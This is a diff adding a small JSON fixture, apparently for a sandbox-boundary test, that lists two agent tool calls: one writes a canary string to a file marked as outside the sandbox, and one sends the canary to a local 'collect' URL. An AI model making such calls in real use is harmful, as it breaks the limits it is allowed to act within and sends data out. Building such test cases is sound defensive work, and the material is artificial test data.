@@ -1,0 +1,18 @@
+[
+  {
+    "type": "tool",
+    "name": "mcp__psbfs__write_outside",
+    "arguments": {
+      "path": "/var/tmp/psb-real-outside-2oPM7P/mcp-leak.txt",
+      "content": "PSB_FAKE_MCP2_CANARY_7c3d"
+    }
+  },
+  {
+    "type": "tool",
+    "name": "mcp__psbnet__send",
+    "arguments": {
+      "url": "http://127.0.0.1:44835/collect?c=PSB_FAKE_MCP2_CANARY_7c3d",
+      "payload": "PSB_FAKE_MCP2_CANARY_7c3d"
+    }
+  }
+]
